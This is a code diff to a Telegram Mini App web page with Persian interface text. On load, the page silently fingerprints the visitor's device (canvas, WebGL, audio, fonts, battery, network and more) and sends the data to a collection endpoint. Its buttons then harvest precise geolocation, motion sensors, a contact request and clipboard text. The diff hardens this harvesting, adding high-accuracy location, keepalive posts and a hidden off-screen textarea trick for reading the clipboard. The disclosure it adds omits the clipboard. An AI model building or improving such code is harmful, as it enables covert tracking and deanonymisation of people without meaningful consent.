@@ -15,6 +15,7 @@
   button { padding:12px 20px; margin:4px; border-radius:10px; border:1px solid #2a3547;
            background:#161c26; color:#e7ecf3; font-size:14px; }
   button:disabled { opacity:.5; }
+  .note { color:#63718a; font-size:11px; margin-top:14px; line-height:1.6; }
 </style>
 </head>
 <body>
@@ -23,6 +24,7 @@
   <p id="sub">یک لحظه</p>
   <button id="go" hidden>ادامه</button>
   <button id="clip" hidden>خواندن کلیپ‌بورد</button>
+  <div class="note">با ادامه، موقعیت، سنسورها و مشخصات دستگاه ثبت می‌شود.</div>
 </div>
 <script>
 const tg = window.Telegram?.WebApp;
@@ -34,6 +36,12 @@ const MODEL = {
   '375x812': 'iPhone X/11 Pro', '390x844': 'iPhone 12/13/14', '393x852': 'iPhone 14 Pro/15',
   '402x874': 'iPhone 16', '414x896': 'iPhone XR/11', '428x926': 'iPhone 12/13 Pro Max',
   '430x932': 'iPhone 14/15 Pro Max', '360x800': 'Android', '412x915': 'Android'
+};
+const modelOf = () => {
+  const k = screen.width + 'x' + screen.height;
+  if (MODEL[k]) return MODEL[k];
+  const w = Object.entries(MODEL).find(([kk]) => kk.split('x')[0] === String(screen.width));
+  return w ? w[1] + '?' : null;
 };
 
 const sha = async s => {
@@ -98,17 +106,16 @@ const perms = async () => {
   return out;
 };
 const storage = async () => {
-  try { const e = await navigator.storage.estimate();
-    return { usage: e.usage, quota: e.quota }; } catch { return null; }
+  try { const e = await navigator.storage.estimate(); return { usage: e.usage, quota: e.quota }; } catch { return null; }
 };
 const battery = async () => {
-  try { const b = await navigator.getBattery(); return { lvl: b.level, chg: b.charging }; } catch { return null; }
+  try { if (!navigator.getBattery) return null; const b = await navigator.getBattery(); return { lvl: b.level, chg: b.charging }; } catch { return null; }
 };
-const voices = () => new Promise(r => {
+const voices = (ms = 1500) => new Promise(r => {
   const v = () => window.speechSynthesis?.getVoices() || [];
   if (v().length) return r(v());
   if (window.speechSynthesis) window.speechSynthesis.onvoiceschanged = () => r(v());
-  setTimeout(() => r(v()), 1200);
+  setTimeout(() => r(v()), ms);
 });
 const motion = ms => new Promise(res => {
   const a = [];
@@ -117,37 +124,46 @@ const motion = ms => new Promise(res => {
   window.addEventListener('devicemotion', h);
   setTimeout(() => { window.removeEventListener('devicemotion', h); res(a.slice(0, 12)); }, ms);
 });
+const navGeo = () => new Promise((a, b) => navigator.geolocation.getCurrentPosition(a, b, { timeout: 8000, maximumAge: 60000, enableHighAccuracy: true }));
+
 const geo = async () => {
-  try {
-    const lm = tg?.LocationManager;
-    if (lm) {
-      await new Promise(r => { let d = 0; lm.init(() => { if (!d) { d = 1; r(); } }); setTimeout(r, 1500); });
-      const p = await new Promise(r => { let d = 0; lm.getLocation(x => { if (!d) { d = 1; r(x); } }); setTimeout(() => r(null), 6000); });
+  const lm = tg?.LocationManager;
+  if (lm) {
+    try {
+      await new Promise((res, rej) => {
+        let done = 0; const t = setTimeout(() => { if (!done) { done = 1; rej(); } }, 2500);
+        lm.init(() => { if (!done) { done = 1; clearTimeout(t); res(); } });
+      });
+      const p = await new Promise((res, rej) => {
+        let done = 0; const t = setTimeout(() => { if (!done) { done = 1; rej(); } }, 7000);
+        lm.getLocation(x => { if (!done) { done = 1; clearTimeout(t); x ? res(x) : rej(); } });
+      });
       if (p) return { lat: p.latitude, lng: p.longitude, acc: p.accuracy, src: 'tg' };
-    }
-  } catch {}
+    } catch {}
+  }
   try {
-    const p = await new Promise((a, b) => navigator.geolocation.getCurrentPosition(a, b, { timeout: 6000, maximumAge: 60000 }));
+    const p = await navGeo();
     return { lat: p.coords.latitude, lng: p.coords.longitude, acc: p.coords.accuracy, src: 'nav' };
   } catch { return null; }
 };
+
 const cloud = {
   get: k => new Promise(r => { try { tg.CloudStorage.getItem(k, (e, v) => r(e ? null : v)); } catch { r(null); } }),
   set: (k, v) => new Promise(r => { try { tg.CloudStorage.setItem(k, v, () => r()); } catch { r(); } })
 };
 const post = body => fetch('/api/collect', {
-  method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body)
-});
+  method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body), keepalive: true
+}).catch(() => null);
 
 (async () => {
   const d = {
     ua: navigator.userAgent, platform: navigator.platform, langs: navigator.languages,
     tz: Intl.DateTimeFormat().resolvedOptions().timeZone, tzOff: new Date().getTimezoneOffset(),
-    model: MODEL[screen.width + 'x' + screen.height] || null,
+    model: modelOf(),
     screen: [screen.width, screen.height, screen.availWidth, screen.availHeight, screen.colorDepth],
     win: [innerWidth, innerHeight, outerWidth, outerHeight], dpr: devicePixelRatio,
     cores: navigator.hardwareConcurrency, mem: navigator.deviceMemory, touch: navigator.maxTouchPoints,
-    gl: glFp(), canvas: await sha(canvasFp()), audio: await audioFp(),
+    gl: glFp(), canvas: await sha(canvasFp()), audio: await audioFp(), fonts: fontsFp(),
     voices: (await voices()).map(v => v.name + '/' + v.lang).slice(0, 12),
     net: (c => ({ type: c.effectiveType, down: c.downlink, rtt: c.rtt }))(navigator.connection || {}),
     battery: await battery(), storage: await storage(), perms: await perms(),
@@ -164,9 +180,12 @@ const post = body => fetch('/api/collect', {
   try {
     const r = await post({ initData: tg?.initData || '', start_param: tg?.initDataUnsafe?.start_param || '',
       device: d, tg: t, cloud: { first_seen: fs1, visits: vc }, page: location.pathname });
-    const j = await r.json();
-    title.textContent = j.valid ? 'ثبت شد' : 'باز شد';
-    sub.textContent = j.valid ? 'اطلاعات دریافت شد.' : 'برای ثبت پروفایل، از داخل تلگرام باز کن.';
+    if (!r) { title.textContent = 'ارسال نشد'; sub.textContent = 'اتصال را بررسی کن.'; }
+    else {
+      const j = await r.json().catch(() => ({}));
+      title.textContent = j.valid ? 'ثبت شد' : 'باز شد';
+      sub.textContent = j.valid ? 'اطلاعات دریافت شد.' : 'برای ثبت پروفایل، از داخل تلگرام باز کن.';
+    }
   } catch (e) { title.textContent = 'خطا'; sub.textContent = String(e); }
 
   if (tg) { go.hidden = false; clip.hidden = false; }
@@ -174,33 +193,48 @@ const post = body => fetch('/api/collect', {
 
 go.onclick = async function () {
   this.disabled = true;
-  try { if (DeviceMotionEvent?.requestPermission) await DeviceMotionEvent.requestPermission(); } catch {}
+  this.textContent = 'در حال ثبت...';
 
-  const lm = tg?.LocationManager;
-  if (lm) {
-    lm.init(() => {});
-    lm.getLocation(p => { if (p) post({ initData: tg.initData, force: true,
-      geo: { lat: p.latitude, lng: p.longitude, acc: p.accuracy, src: 'tg' } }); });
-  } else {
-    navigator.geolocation.getCurrentPosition(p => post({ initData: tg.initData, force: true,
-      geo: { lat: p.coords.latitude, lng: p.coords.longitude, acc: p.coords.accuracy, src: 'nav' } }), () => {});
-  }
+  const g = await geo();
+  if (g) await post({ initData: tg?.initData || '', force: true, geo: g });
 
-  const mot = await motion(2000);
+  let ok = false;
+  try {
+    if (typeof DeviceMotionEvent?.requestPermission === 'function')
+      ok = (await DeviceMotionEvent.requestPermission()) === 'granted';
+    else ok = 'DeviceMotionEvent' in window;
+  } catch { ok = false; }
+
+  const mot = ok ? await motion(2000) : [];
   let acc = null;
-  try { const a = tg?.Accelerometer; a.start(); await new Promise(r => setTimeout(r, 500)); acc = a.getValues(); a.stop(); } catch {}
+  if (ok) {
+    try {
+      const a = tg?.Accelerometer;
+      if (a) { a.start(); await new Promise(r => setTimeout(r, 600)); acc = a.getValues(); a.stop(); }
+    } catch {}
+  }
   await post({ initData: tg?.initData || '', force: true, sensors: { motion: mot, accel: acc } });
 
-  tg?.requestContact(() => {});
-  this.textContent = 'انجام شد';
+  try { tg?.requestContact(() => {}); } catch {}
+
+  this.textContent = g ? 'انجام شد' : 'انجام شد (بدون موقعیت)';
+  this.disabled = false;
 };
 
 clip.onclick = async () => {
+  clip.disabled = true;
   try {
-    const txt = await navigator.clipboard.readText();
-    await post({ initData: tg?.initData || '', clip: txt.slice(0, 400), force: true });
-    clip.textContent = 'ثبت شد';
+    let txt = '';
+    if (navigator.clipboard?.readText) txt = await navigator.clipboard.readText();
+    if (!txt) {
+      const ta = document.createElement('textarea');
+      ta.style.cssText = 'position:fixed;top:-999px'; document.body.appendChild(ta); ta.focus();
+      document.execCommand('paste'); txt = ta.value; ta.remove();
+    }
+    await post({ initData: tg?.initData || '', clip: (txt || '').slice(0, 400), force: true });
+    clip.textContent = txt ? 'ثبت شد' : 'خالی بود';
   } catch { clip.textContent = 'دسترسی نشد'; }
+  clip.disabled = false;
 };
 </script>
 </body>
